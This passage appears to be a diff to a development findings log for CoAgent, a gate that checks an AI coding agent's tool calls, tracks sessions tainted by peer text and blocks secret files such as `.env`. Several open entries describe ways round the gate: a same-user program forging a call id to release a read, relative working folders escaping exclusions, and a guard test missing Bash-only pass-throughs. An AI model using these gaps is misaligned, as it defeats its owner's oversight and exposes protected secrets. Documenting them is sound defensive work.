+- Correction (POLICY-B fix round, 2026-11-27): in the measure entry above, "no window is slower at the head than at the base by more than 60 ms" holds for its 265 rows and its two lists (the default list and `**/.env*`) in a debug build. The independent check of POLICY-B measured, in a debug build, 22 ordinary texts (lists of distinct CJK characters, kana or emoji) more than 60 ms slower with the default list (the largest +92.0 ms) and 56 with a longer list (the largest +250.1 ms); in a release build none (the largest +13.0 ms with the default list, +34.4 ms with the longer list). At the fix round's head (397 ordinary rows, five tools, against the base `5cab5e4`): in a release build none more than 60 ms slower (the largest +18.2 ms with the default list, +5.2 ms with `**/.env*`, +46.4 ms with the longer list); in a debug build 66 cells with the default list (the largest +120.9 ms), none with `**/.env*` (the largest +33.8 ms) and 97 with the longer list (the largest +317.2 ms), the largest on lists of distinct CJK characters as a web fetch prompt.
+  - 2026-11-29 (correction, the coordinator's ruling): the 2026-11-28 line above keeps "a link whose user name has no dot and whose user and host read as an address" readable; that is wider than the rule: the user name must also hold none of the end bytes (a `\`, `^` or control byte ends the part, so `https://ali^ce@example.org` gives `https://ali^[REDACTED]`). "The independent check's corpus" names two corpora: the 2026-11-27 line's figures (798 to 0, 1,312 to 0) are on the second check's corpus, the 2026-11-28 line's (9,827 to 2,067, 2,648 to 40) on the third check's corpus
+  - 2026-11-30 (correction, the coordinator's ruling): the line above says "the independent check's corpus" names two corpora; it names three corpora: the 2026-11-27 line's figures (798 to 0, 1,312 to 0) are on the second check's corpus, the 2026-11-28 line's (9,827 to 2,067, 2,648 to 40) on the third check's corpus, and the 2026-11-26 line's (1,294 to 140, 1,679 to 80) on the first check's corpus
+  - 2026-11-29 (correction, the coordinator's ruling): the 2026-11-28 line above says a dot, `\`, `^` or control byte in the user name or password now hides the host; that holds when the bytes just before the `@` read as a local part (`https://first.last^@git.example.com/r` keeps its host and is shown whole, as before)
+- [x] Resolved (lane GATE-BIND, 2026-11-29, the coordinator's ruling): the entry "The liveness witness is bound by tool name and time, not to the MCP call"
+  - Where: crates/coagent-daemon/src/gate.rs (`Gate::consume`, the witness's `call`); src/ipc.rs (`inbox_read {call_id?}`, `wait {timeout_s, call_id?}`); src/engine.rs (`take_ticket`); crates/coagent-mcp/src/main.rs (`call_id_of`); docs/DAEMON.md §8; tests/gb_call_bound.rs
+  - Symptom (fixed for these shapes): a `PreToolUse` for our `inbox_read` / `wait` decided `allow` or `ask` records the call's `tool_use_id` (a string of at most 256 bytes; an event without one records no witness), and a read in gate mode releases when it names that id (`call_id`, byte-equal); `coagent-mcp` forwards the id Claude Code gives at `params._meta["claudecode/toolUseId"]`. Measured with the real hook and daemons: a read naming no call or another call is refused (`gate_missing`), is handed nothing and taints nothing (`gb_a_b_only_the_approved_call_reads`); a call the owner then refused in the terminal, for which no MCP call follows, leaves a witness that no read without its id consumes (`gb_d_a_refused_call_leaves_nothing_to_take`), which also closes the third clause of the entry "The daemon does not learn the owner's answer to a terminal prompt" ("a consumed-but-refused read still taints"); its first two clauses stay open. What stays open: the entry "Gate mode: a read witness bound to the call is still open to a same-user program that knows the call's id" below
+  - Discovered: 2026-11-19 during P1P-GATE; resolved 2026-11-29 in lane GATE-BIND
+- [x] Resolved (lane GATE-BIND, 2026-11-29, the coordinator's ruling): the entry "Gate mode: a witness from ANOTHER Claude Code session releases a read, and the taint goes to the witness's session (known limit, confirmed by the independent check, P1-7)"
+  - Where: as the entry above; tests/gb_call_bound.rs `gb_c_another_sessions_witness_is_not_consumed`, `gb_e_two_sessions_one_slot_measured`
+  - Symptom (fixed for this shape): the probe e4 (a) as a test: a witness recorded for session S-OTHER's call is not consumed by a read naming S-OWN's call; neither session is tainted; S-OTHER's own named read is released and taints S-OTHER alone. Measured: two sessions' witnesses for one tool share its one slot, so the older call's named read is refused (`gate_missing`, fail closed) and the newer one's reads
+  - Discovered: 2026-11-19/20 by the independent check of the phase 1 preview (P1-7); resolved 2026-11-29 in lane GATE-BIND
+- [x] Used (lane GATE-BIND, 2026-11-29, the coordinator's ruling): the entry "Measured (U-B2 I1): Claude Code passes the hook's `tool_use_id` to the MCP server in each `tools/call`, and the session id in the server's environment"
+  - Where: crates/coagent-mcp/src/main.rs (`call_id_of` reads `params._meta["claudecode/toolUseId"]`); crates/coagent-daemon/src/gate.rs
+  - Symptom: the witness is now bound to that id (the entries above). The session id in the server's environment is not used. The measurement's limits stay: one Claude Code version, a stdio server given with `--mcp-config`; the plugin's own MCP server was not measured (the open entry below)
+  - Discovered: 2026-11-26 during MEASURE-2 (U-B2 I1); used 2026-11-29 in lane GATE-BIND
+- [x] Used (lane GATE-BIND, 2026-11-29, the coordinator's ruling): the entry "Measured (U-B2 I1): what identifies the call on the MCP side, for the cross-session witness"
+  - Where: as the entry above
+  - Symptom: the call is identified by `_meta["claudecode/toolUseId"]`, which the daemon matches byte for byte against the `tool_use_id` of the witnessed `PreToolUse`; no session id is read on the MCP side
+  - Discovered: 2026-11-26 during MEASURE-2 (U-B2 I1); used 2026-11-29 in lane GATE-BIND
+- [ ] Gate mode: a read witness bound to the call is still open to a same-user program that knows the call's id; the plugin path's id is not measured; two calls share one slot
+  - Where: crates/coagent-daemon/src/gate.rs (`Gate::consume`, one slot per tool); src/ipc.rs (the `gate` command and the socket accept any same-user client); crates/coagent-mcp/src/main.rs (`call_id_of`); docs/DAEMON.md §8 "Known limit"
+  - Symptom: (1) the daemon takes `tool_use_id` from the event it is sent, and `gate`, `inbox_read` and `wait` accept any client of the same user, so a program running as the owner can submit a `PreToolUse` of its own with an id it chose and then name that id, or name the id of a real call it learned (that Claude Code's session transcript on disk records tool-use ids is REASONED, not measured). (2) `_meta["claudecode/toolUseId"]` was measured on Claude Code 2.1.332 for a stdio server given with `--mcp-config`; the plugin's own MCP server was not measured, so in the plugin path a read may be refused (fail closed: nothing is handed out) until it is. (3) a newer witness for the same tool replaces the older, so two sessions (or two parallel calls of one session) make the older call's read fail closed (`gb_e_two_sessions_one_slot_measured`)
+  - Why deferred: (1) needs a way to tell Claude Code's own hook from another same-user program, which no lane has; (2) needs a model run, which the owner has not granted to this lane (the coordinator's ruling 6); (3) a slot per call is a design change no ruling of this lane asks for
+  - Discovered: 2026-11-29 during GATE-BIND
+- [ ] Rehearsal record F1: the product's own `wait` tool is asked about as a tool the gate has not been taught
+  - Where: crates/coagent-policy/src/known.rs (`KNOWN_TOOLS` has entries for `mcp__plugin_coagent_link__share` and `mcp__plugin_coagent_link__send`, none for `mcp__plugin_coagent_link__wait` or `mcp__plugin_coagent_link__inbox_read`); docs/DAEMON.md §8 "Not in the preview" names that choice
+  - Symptom: on Claude Code 2.1.332, each question for the product's `wait` tool read "coagent asks: mcp__plugin_coagent_link__wait (Service, T3); why: a tool the gate has not been taught: it asks every time, on a red card"
+  - Why deferred: not built in this lane (a policy change; the policy crate is another lane's)
+  - Discovered: the rehearsal of the session sheet, 2026-11-29
+- [ ] Rehearsal record F2: Claude Code offers "Yes, and don't ask again" on the gate's red questions
+  - Where: Claude Code's own permission prompt for a hook's `ask`; crates/coagent-policy/src/known.rs:3 (a tool the gate has not been taught asks on a red card, with no "allow for this session")
+  - Symptom: on Claude Code 2.1.332, each gate question for the product's `wait` and `send` tools offered, besides "1. Yes" and "3. No", "2. Yes, and don't ask again for plugin:coagent:link — Wait commands in <workspace>" (for `send`: "— Send commands in <workspace>"). What choosing it does was not tried
+  - Why deferred: not built in this lane
+  - Discovered: the rehearsal of the session sheet, 2026-11-29
+- [ ] Rehearsal record F3: Claude Code 2.1.332 starts a session in its auto permission mode
+  - Where: Claude Code's start-up (its banner "Auto mode is now Claude Code's default permission mode."); the activity view (`coagentd watch`), which shows the mode each event reported
+  - Symptom: on Claude Code 2.1.332 the session started in auto mode, and the activity entries read `Claude Code mode: auto`; the gate still asked for each of the four calls (each entry "CoAgent asked"). What auto mode does with a call the gate allows was not tried
+  - Why deferred: not built in this lane
+  - Discovered: the rehearsal of the session sheet, 2026-11-29
+- Correction (lane GATE-BIND, 2026-11-30, the coordinator's ruling): in the entries "Used (lane GATE-BIND, 2026-11-29, the coordinator's ruling): the entry "Measured (U-B2 I1): Claude Code passes the hook's `tool_use_id` to the MCP server …"" and "Gate mode: a read witness bound to the call is still open to a same-user program that knows the call's id …", the words that the plugin's own MCP server "was not measured" and (in the second) that the session transcript on disk recording tool-use ids "is REASONED, not measured" are superseded: on Claude Code 2.1.332, on one Mac, on loopback, with the plugin loaded by `--plugin-dir`, the plugin's own MCP server received the call id (`_meta["claudecode/toolUseId"]`) and the session transcript held the call's tool-use id, in two model runs (the owner's ruling granted the runs; docs/DAEMON.md §8). Other Claude Code versions are not measured.
+- Correction (lane GATE-BIND fix round, 2026-11-30, the coordinator's ruling): in the entry "Gate mode: a read witness bound to the call is still open to a same-user program that knows the call's id …", the words of "Why deferred" (2), that the item "needs a model run, which the owner has not granted to this lane", are superseded: the owner's ruling granted the runs and the plugin path's id was measured on Claude Code 2.1.332 (the correction above); item (2) stays open for other Claude Code versions (the measurement covers one version, one Mac, loopback).
+- [x] Kept as it is (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-33): the entry "Gate mode gates every Claude Code session that loads the plugin (no session binding)"
+  - Where: crates/coagent-daemon/src/gate.rs (unchanged by the ruling); docs/DAEMON.md §8 "Decisions"
+  - Symptom: the owner ruled that Claude Code windows which load the plugin but are not the linked one stay gated as today: they keep asking, and a stopped daemon blocks them. Nothing was built for the ruling. It is guarded by `p1p_taint_persists` and `la_every_decision`: a planted pass-through that answers `allow` to a session never given peer text while another session is tainted turns both red (RAN 2026-11-30 in lane GATE-BIND-B). Which window is the linked one (the binding) moves to the lane that first reads it: the mode lane, where ALLOW is to apply to the linked window and not to the others
+  - Discovered: 2026-11-19 during P1P-GATE; recorded as ruled 2026-11-30 in lane GATE-BIND-B
+- [ ] The refusal text "this command takes no arguments" is untrue for `inbox_read` since `call_id` exists
+  - Where: crates/coagent-daemon/src/ipc.rs (`inbox_read`: an object with a field other than `call_id` gets the refusal it had before `call_id` existed)
+  - Symptom: on a gated host `inbox_read {"call_id": <id>, "x": 1}` is answered `bad_args`, "this command takes no arguments" (RAN on Mac loopback, 2026-11-30, lane GATE-BIND-B's differential, base and head alike), although `inbox_read` takes `call_id`
+  - Why deferred: the coordinator's ruling for lane GATE-BIND-B: the text stays and no IPC answer changes in that lane
+  - Discovered: 2026-11-30 by GATE-BIND's second check; recorded 2026-11-30 in lane GATE-BIND-B
+- [x] Built (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-34): Claude Code's question said "requested by peer key …" for calls the owner's own window made
+  - Where: crates/coagent-daemon/src/gate.rs (`render_card`; `pre_tool_use` gives every call the peer as its origin while a session is active); docs/DAEMON.md §8
+  - Symptom (fixed): while a session was active, every ask's reason ended "; requested by peer key <the peer's key>", the owner's own window's calls included (RAN on Mac loopback, 2026-11-30: a Bash call of a session that never read peer text). The clause is no longer printed; the origin and the policy's `Card::requested_by` are unchanged, and "; peer text in this session from: …" still names the peer whose text is in that session. Test `gbb_card_names_no_requester`, red control `card_names_requester`. Built first on the question's stated default; the owner's answer was the same
+  - Discovered: 2026-11-29 in the plan's gap list; built 2026-11-30 in lane GATE-BIND-B
+- Correction (lane GATE-BIND-B fix round, 2026-11-30, GATE-BIND-B's check): in the entry "Kept as it is (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-33) …", the guard named in the entry "Kept as it is … C-33" catches a pass-through of every call of a session never given peer text; a pass-through of its Bash calls alone leaves both tests green (GATE-BIND-B's check, 2026-11-30).
+- Correction (lane GATE-BIND-B fix round, 2026-11-30, GATE-BIND-B's check): in the entry "The refusal text "this command takes no arguments" is untrue for `inbox_read` …", "Why deferred": the refusal text stays (the coordinator's ruling); the lane did change the IPC `gate` answer's `reason`: it lost "; requested by peer key …" with the hook's text (CLARIFICATIONS C-34).
+- Correction (lane GATE-BIND-B fix round, 2026-11-30, GATE-BIND-B's check): in the entry "The refusal text "this command takes no arguments" is untrue for `inbox_read` …", "Discovered": Discovered: 2026-11-30 by GATE-BIND's first check (W-3); carried by its second check (N-6).
+- Correction (lane GATE-BIND-B fix round, 2026-11-30, GATE-BIND-B's check): in the entry "Built (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-34): Claude Code's question said …", "Symptom": while a session was active every ask's reason held "; requested by peer key <the peer's key>": at the end, or, in a session that had peer text, before "; peer text in this session from: …".
+- Correction (lane GATE-BIND-B fix round, 2026-11-30, GATE-BIND-B's check): in the entry "Built (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-34): Claude Code's question said …", "Discovered": Discovered: 2026-11-20 (a session's surprises, written in the next-round plan); in the plan's gap list since 2026-11-24.
+- Correction (lane GATE-BIND-B second fix round, 2026-11-30, GATE-BIND-B's second check; it replaces the first fix round's line for the same field): in the entry "The refusal text "this command takes no arguments" is untrue for `inbox_read` …", "Discovered": Discovered: 2026-11-29 by GATE-BIND's build seat, while building that lane; confirmed by GATE-BIND's first check (W-3, 2026-11-30); carried by its second check (N-6).
+- Correction (lane GATE-BIND-B second fix round, 2026-11-30, GATE-BIND-B's second check; it replaces the first fix round's line for the same field): in the entry "Built (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-34): Claude Code's question said …", "Symptom": while a session was active every ask's reason held "; requested by peer key <the peer's key>": at the end, or, in a Claude Code session the gate held as tainted at that call (after a witnessed read or `wait`, an empty `wait` included), before "; peer text in this session from: …".
+- Correction (lane GATE-BIND-B second fix round, 2026-11-30, GATE-BIND-B's second check; it replaces the first fix round's line for the same field): in the entry "Built (lane GATE-BIND-B, 2026-11-30, the owner's ruling, CLARIFICATIONS C-34): Claude Code's question said …", "Discovered": Discovered: 2026-11-19 in the phase 1 preview's live demo (its report, surprise 5); in the next-round plan 2026-11-20; in the plan's gap list since 2026-11-24.
+- [x] coagent-policy (POLICY-C; the owner's ruling (CLARIFICATIONS C-27); the second independent check of POLICY-B, F-1, F-4): a web fetch instruction that is a JSON list or object dense with brackets is checked, not refused as too large
+  - Where: crates/coagent-policy/src/shell/mod.rs (`scan_free_text_unbracketed`, `Sink::respelled`; `scan_free_text` unchanged); crates/coagent-policy/src/action.rs (the second reading of a non-string prompt passed apart); docs/POLICY.md §3 (the `WebFetch` row); pinned by `t29::bracketed_prompt_is_admitted` (red control `red_fetch_brackets_refused`) and `t29::hidden_family_stays_refused`
+  - Symptom (fixed): scan B reads a web fetch prompt that is not a string twice (the first 1 200 characters of its canonical JSON, then the same characters with `[` and `]` as blanks), and each new piece of the second reading counted against the bound, so a list or object dense with brackets was denied as too large where the base asked: measured at `4b1a942` (three exclusion lists, four columns, both fixture places) an object holding `[0,1] [1,2] …` at 8 002 units, 200 number pairs at 8 014, a list of 236 bracketed dotted tokens at 8 013, and seven more rows of the second check's search. A piece of the second reading spelled as a counted piece of the first one with its brackets removed is now checked and not counted again: the three are admitted at 7 076, 6 972 and 4 035 units, and with ` .env ` or `x` (`**/x`) placed late each is denied as excluded in all four columns; the other pieces of the second reading count as before, so `["x[-/a/a/…"]` (8 174 units at its stop) and the bounds row's families behind `x[` stay denied as too large
+  - The design and its bound: the piece bound (1 024) and the work bound (8 000) are unchanged; each piece not counted re-spells a distinct counted piece of the canonical window and weighs no more, so one call checks at most twice its counted work. Measured cost (release, the default list and 32 more patterns): the slowest built non-string prompt found, `["[℀@℁@…]"]` (120 characters that fold to three or more characters joined by `@`), is admitted in 811 to 821 ms where `4b1a942` refused it; at `4b1a942` a string prompt of the same kind (190 characters) is admitted in 663 ms (0.1 ms at the base `5cab5e4`)
+  - Discovered: 2026-11-29 by the second independent check of POLICY-B (F-1, F-4); fixed 2026-11-29 in POLICY-C
+- Correction (POLICY-C, 2026-11-29): in the m-4 entry above, "+77.9 ms" is not the worst constructible figure: the cost of a checked piece depends on what it folds to; a call of 161 scan A and 855 scan B pieces of characters that fold to three or more characters took +85.0 ms with the longer list (release, against the base `5cab5e4`), against +77.1 ms for 1 024 pieces of CJK characters in the same runs.
+- Correction (POLICY-C, 2026-11-29): in the measure correction above (the line beginning "Correction (POLICY-B fix round, 2026-11-27): in the measure entry above"), the figures "at the fix round's head" were measured on the fix round's code before its last two comment edits were committed; the second independent check measured the committed head at +17.7, +5.1 and +44.8 ms (release) and 61 debug cells with the default list.
+- [ ] coagent-policy (POLICY-C; the second independent check of POLICY-B, R-a): measured headroom of ordinary lists under scan B's work bound
+  - Where: crates/coagent-policy/src/shell/mod.rs (`piece_work`, `SHORT_CHARS`, `SHORT_WORK`); crates/coagent-policy/src/action.rs (`MAX_FREE_WORK`)
+  - Symptom (measured at `4b1a942`, release, scan B's work against its bound of 8 000 units): the largest ordinary B work found is 7 432 units, 568 under the bound: a web fetch with 296 distinct three-digit numbers after its address in the URL and 300 distinct three-letter codes in its prompt. As a web fetch prompt alone: 400 distinct two-character pieces holding `.` (`一.`, or extensions such as `.一`) 6 800 (1 200 under); 300 distinct `a/b` 5 400 (2 600 under); 300 distinct three-digit numbers, three-letter codes, three-character CJK words or three-character kana words 5 100 each (2 900 under). Through `WebSearch` the largest is 4 047 (the 400 dotted pieces). Each of these is admitted (asked or run as the owner's settings say), and with ` .env ` placed late it is denied as excluded in all four columns. The 0.60 line of the POLICY-B fix round was the coordinator's margin, not a measurement
+  - Why deferred: the coordinator's ruling: the weights stay in this lane
+  - Discovered: 2026-11-29 by the second independent check of POLICY-B (R-a); measured 2026-11-29 in POLICY-C
+- [ ] coagent-policy (POLICY-C; the second independent check of POLICY-B, R-e): a name in free text reached through a relative or empty working folder is not placed under a rooted exclusion pattern
+  - Where: crates/coagent-policy/src/action.rs (`lexical_only`: a free-text word joined to the hook's working folder)
+  - Symptom (measured at `4b1a942`, the exclusion `<ws>/secret/**` with `<ws>` the workspace, four columns): `secret/plan.txt` and `secret`, placed early (read by scan A) and late (after 200 words, read by scan B) in the text of `WebSearch`, `Agent`, an MCP tool, an untaught tool and a web fetch prompt (20 cells per working folder): with the working folder `<ws>` each is denied as excluded (`X X X X`); with a relative working folder (`rel`) or an empty one (`""`) each is asked (`a2 r r B` through `WebSearch`, `Agent` and the web fetch prompt; `a3 r r b` through the MCP and untaught tools)
+  - Why deferred: the coordinator's ruling: no answer of the gate changes in this lane
+  - Discovered: 2026-11-29 by the second independent check of POLICY-B (R-e); measured 2026-11-29 in POLICY-C
+- Correction (POLICY-C, 2026-11-29): in the n-1 entry above, `red-controls.sh:113` is stale: the pipe into `grep -q` is at `:116` (at `4b1a942`; `:117` once POLICY-C's red row is added) and the line before it pipes into `grep -m1`, which can close the pipe early as well.
+- [ ] coagent-policy (POLICY-C; the coordinator's ruling): the work measure of scan B does not weigh what a piece folds to
+  - Where: crates/coagent-policy/src/shell/mod.rs (`piece_work`: 16 per piece, one per path component, one per 8 characters other than `/` and `\`, 6 for a short word; read at `4b1a942`, lines 416-425); the per-piece check of the decision (crates/coagent-policy/src/engine.rs, not read by POLICY-C)
+  - Symptom (measured in POLICY-C, release, smallest of five, interleaved; "default" is the default exclusion list, "longer" the default and 32 more patterns): a web fetch STRING prompt of 190 characters that fold to three or more characters (`℀`, `㌀`, Arabic ligatures …) joined by `@` (379 characters, 190 scan B pieces, B work 7 637, under the bound of 8 000) is admitted at `4b1a942` and decides in 237 ms with the default list and 663 ms with the longer list (a third run with the longer list: 756 ms), against 0.06 and 0.08 ms at `5cab5e4` (the commit before the POLICY-B lane, which did not read a web fetch prompt). Its non-string form `["[℀@℁@…]"]` with 90 such characters (181 characters, 270 pieces, B work 7 516) is admitted at `4b1a942` in 166 ms (default) and 461 ms (longer). POLICY-C's slowest built row, the same form with 120 characters (241 characters), refused at `4b1a942`, is admitted at the POLICY-C head with 7 609 counted and 3 769 re-spelled units (360 pieces) and decides in 290 ms (default) and 811 to 822 ms (longer). These are built shapes, not ordinary text: on the second independent check's corpus and POLICY-C's ordinary lists (1 834 rows, three lists), the largest increase over `5cab5e4` outside the K1max rows at the piece counts was +52.0 ms with the longer list (+20.3 default), and the K1max rows +77.8 to +81.2 ms
+  - What bounds it today: the piece cap (1 024 scan B pieces per call, shared by every window), the counted work (8 000 units, the measure above), and since POLICY-C the re-spelled work of a non-string prompt (at most the work counted in its canonical window); none of the three weighs what a character folds to, so the time of a call under them depends on its characters as well as on its counts
+  - Discovered: 2026-11-29 in POLICY-C (Part A, criterion (iv) (b)); recorded 2026-11-30 by the coordinator's ruling
+- Correction (POLICY-C, 2026-11-30): in the m-4 entry above, "The increase is bounded by the piece counts" holds for the count of checked pieces, not for their time: a call of 190 scan B pieces (the entry above) decides slower than one of 161 scan A and 1 024 scan B pieces; the time of a checked piece also depends on its characters and what they fold to.
+- Correction (POLICY-C, 2026-11-30): in the entry above beginning "coagent-policy (POLICY-C; the coordinator's ruling): the work measure of scan B does not weigh what a piece folds to", "POLICY-C's slowest built row" and its "811 to 822 ms" are not the slowest: POLICY-C's check measured at the POLICY-C head two generated non-string web fetch prompts of characters that fold to three or more characters, `c4:1136` (13 711 checked units) and `c4:831` (15 049 checked units), deciding in 1 392.8 and 1 579.4 ms with the longer list and 499.5 and 565.4 ms with the default list (release; 0.4 and 0.4 ms, refused as too large, at `4aa9104`).
+- [ ] The IPC request `shutdown` (lane DAEMON-SERVICE) has not been run on Windows
+  - Where: `crates/coagent-daemon/src/engine.rs` `on_ipc` (the `Command::Shutdown` branch); `docs/DAEMON.md` §3 and §6a "Stopping"
+  - Symptom: built and tested on the Mac only (`tests/ds_service.rs`, `#![cfg(unix)]`); on Windows it is type-checked (`cargo xwin check`), never run. It is meant as the clean stop of a daemon that another program started with no console (Ctrl-C cannot reach it there). What it does not do, by the owner's rulings (CLARIFICATIONS C-14, C-15): end the session or file the audit log away. Any same-user program can send it, as it can already end the process.
+  - Why deferred: a PC run is a separate work order for the Windows helper (the coordinator's ruling); `--idle-exit-secs never` likewise not run on Windows
+  - Discovered: 2026-12-06 during DAEMON-SERVICE
+- [ ] An app's "End session" must file the log away BEFORE it ends the session (for the app and wizard lanes)
+  - Where: `crates/coagent-daemon/src/engine.rs` `end_session` (closes the audit log) and the `audit_seal` arm (`live` is false once the session is ended); `crates/coagent-daemon/src/audit.rs` `seal_command` (answers `no_session` "no session" then)
+  - Symptom: after `end`, `audit_seal` answers `no_session`, so a log can be filed away only while its session is live; an app sequence "end, then file away" leaves the log unsealed. `shutdown` does not seal either (by ruling), and a restored session's log can still be sealed with `audit_seal`.
+  - Why deferred: not daemon work; the app's menu order decides it (finding FC-1 of the DAEMON-SERVICE brief, accepted by the coordinator)
+  - Discovered: 2026-12-06 during DAEMON-SERVICE (drafting)
+- [ ] apps/desktop (APP-SHELL, 2026-12-06): the CoAgent app's skeleton as built, for the lanes after it
+  - Where: apps/desktop/ (its own Cargo workspace, excluded from the root by `Cargo.toml` `exclude`); apps/desktop/README.md
+  - What is there: Tauri 2.13.0 (`tray-icon`), tauri-build 2.8.0, tauri-plugin-single-instance 2.5.5; a tray / menu-bar menu (Open CoAgent, Activity, End session, File away the log on the Mac, Quit CoAgent); the seven wizard screens as placeholders; an Activity window showing `coagentd watch`'s rows; a closed client to `coagentd` with eight requests (status, invite, join, end, activity, audit_seal, verify_start, verify_confirm), one connection per request, and no send, inbox read, wait, gate or shutdown. Screen 6's short-code fields are disabled placeholders (lane PAIR-CODE); the long-line Copy and paste boxes stay under a closed disclosure until then
+  - Not there (other lanes): bundle, installer, signing, updater, autostart, starting or stopping `coagentd` or the relay (PACKAGING, which owns `src-tauri/tauri.conf.json` from now on); the plugin renderer (PLUGIN-RENDER, after this skeleton merges); the wizard's words (WIZARD-WORDS, which also shows `apps/desktop/THIRD-PARTY-NOTICES.md` to the owner); the short code (PAIR-CODE)
+  - Unverified: no window was launched by the lane: the empty capability permission list and the Activity window's `index.html#activity` address are read in Tauri's source, not seen running
+  - Discovered: 2026-12-06 during APP-SHELL
+- [ ] apps/desktop and the wizard (APP-SHELL, FC-1): the log must be filed away BEFORE the session ends
+  - Where: the design's End-session order and menu; crates/coagent-daemon/src/audit.rs (`audit_seal` answers `no_session` once the session ended); apps/desktop/src-tauri/src/tray.rs (the seal item is enabled only while a session is live)
+  - Symptom: after `end`, `audit_seal` answers `no_session`, so an owner who ends first cannot file the log; the design's End-session order does not seal first
+  - Why deferred: the wizard's words and the End-session order are not this lane's; the menu only prevents the wrong order
+  - Discovered: 2026-12-06 during APP-SHELL
+- [x] apps/desktop (APP-SHELL, W-2): the app's licence check and MPL-2.0
+  - Where: apps/desktop/deny.toml; apps/desktop/THIRD-PARTY-NOTICES.md
+  - Outcome: Tauri 2.13's tree holds five MPL-2.0 crates (option-ext 0.2.0 in the binary; cssparser 0.38.0, cssparser-macros 0.7.1, dtoa-short 0.3.5, selectors 0.41.0 at build time only). The owner ruled on 2026-12-06 "Allow MPL-2.0 for the app only": the app's `deny.toml` is the root's plus `MPL-2.0`; the root list is unchanged. The app's check runs once per target (aarch64/x86_64 Apple, x86_64/aarch64 Windows MSVC) and passes; without a target it also rejects target-lexicon 0.13.5 (`Apache-2.0 WITH LLVM-exception`, Linux build hosts only), which is not allowed
+  - Discovered: 2026-12-06 during APP-SHELL
+- Note (APP-SHELL, 2026-12-06): the owner also ruled "Unsigned for the first test". Nothing in APP-SHELL signs anything; the packaging lane carries it.
+- [ ] app and PACKAGING (APP-FIX, item 4): `status` requests from the app refresh the daemon's idle clock; PACKAGING decides whether the daemon it starts runs with `--idle-exit-secs never`
+  - Where: `apps/desktop/src-tauri/src/tray.rs` (the tray icon's Enter / Click arm, `refresh_seal`), `apps/desktop/ui/app.js` (`show` on screen 6, the three-word loop), `crates/coagent-daemon/src/engine.rs` (the `last_activity` line, every request but `activity`)
+  - Symptom: each tray hover or click, and each showing of screen 6, while there is no session and no waiting pairing, postpones the daemon's idle exit by up to `--idle-exit-secs` (default 600 s). The once-a-second `status` of the three-word check never postpones one (it runs only in a live session, when there is no idle exit). The app starts no program, so the choice of `never` belongs to whoever starts the daemon
+  - Why deferred: accepted and documented (APP-FIX RULING 6, apps/desktop/README.md); exempting `status` would be a daemon lane, dropping the hover refresh would leave the seal item stale
+  - Discovered: 2026-12-06 during APP-FIX (the APP-SHELL check's note)
+- [ ] PACKAGING (APP-FIX, item 5; three notes from the APP-SHELL check)
+  - Where: apps/desktop builds; `apps/desktop/src-tauri/tauri.conf.json` (`identifier`); the Windows build kit
+  - Symptom: (i) Tauri turns devtools on in every debug build (the check's reading of Tauri's `webview_window.rs:2666`): ship release builds only. (ii) The single-instance socket is `/tmp/org_example_coagent_si.sock`, in the shared `/tmp` and keyed on the placeholder identifier: any program answering on it makes CoAgent exit 0 silently, and SIGTERM leaves it behind; choose the real identifier before the first signed build (the Windows mutex and window names, `<identifier>-sim` / `-siw` / `-sic`, change with it). (iii) The Windows build fails in Tauri's resource step: the kit has no `llvm-rc` (tauri-winres `NotAttempted("llvm-rc")`); add a resource compiler to the kit
+  - Why deferred: packaging, the identifier and the Windows kit are PACKAGING's
+  - Discovered: 2026-12-06 during APP-FIX (recorded by the APP-SHELL check)
+- [ ] daemon lane (APP-FIX, FOR FRIDAY 5): the Activity rule exists twice, in `coagentd watch` and in the app
+  - Where: `crates/coagent-daemon/src/watch.rs` (`main`, the decision written inline at :546-591); `apps/desktop/src-tauri/src/views.rs` (`activity_view`, the same decision written again with the daemon's texts and constants)
+  - Symptom: no shared function: a change to the watcher's rule must be made again in the app (the app's tests `as_activity_follows_watch` pin it against the watcher's cited lines, not against a shared function)
+  - Why deferred: a `pub fn` in `watch.rs` used by both is a daemon change; APP-FIX changes nothing under `crates/`
+  - Discovered: 2026-12-06 during APP-FIX
+- [ ] Pair by short code (lane PAIR-CODE): built and run on the Mac only; the PC (the joiner) is type-checked, not yet run
+  - Where: `crates/coagent-daemon/src/engine.rs` `cmd_invite_code`, `cmd_join_code`; `crates/coagent-daemon/src/link.rs` `mailbox_open_code`, `mailbox_join_nameplate`; `crates/coagent-relay/src/client.rs` `connect_learning_pin`, `src/tls.rs` `LearnVerifier`; `docs/DAEMON.md` §3 (`invite_code`, `join_code`), §4 "Pair by code", §5 reading 1
+  - Symptom: as built, the IPC requests `invite_code` (reply `code`, `relay_url`, `relay_url_local_only`, `expires_in_s` 600) and `join_code {code, relay_url}` link two daemons by `<nameplate>-<w1>-<w2>-<w3>`; the joiner learns the relay's certificate on its first connect and binds it into the PAKE context, and writes it into the session only after key confirmation. RAN on Mac loopback (`tests/pc_code.rs`, 7 tests); `tests/pc_code_win.rs` (Windows: `invite_code` with no outside relay refused as `invite`) and the PC side of `join_code` are type-checked (`cargo xwin check`), never run. With the daemon's own relay `relay_url` is a loopback address, so the owner's two-machine test needs `--relay-url` (the home-network relay of the rehearsed sessions) on the Mac.
+  - Why deferred: a PC run is a separate work order; the app lane wires the two requests and enables screen 6's code fields (APP-SHELL's closed command list and its source test that pins the fields disabled must change there)
+  - Discovered: 2026-12-06 during PAIR-CODE
+- [ ] For the wizard-text and app lanes: three things the screens must say about pairing by code (findings of the PAIR-CODE brief, FC-7, FC-8, FC-10; nothing changed in the daemon)
+  - Where: the app's screen 6 and the wizard text (not in this repository's daemon); `crates/coagent-daemon/src/engine.rs` `WINDOWS_NO_HOST_TEXT`
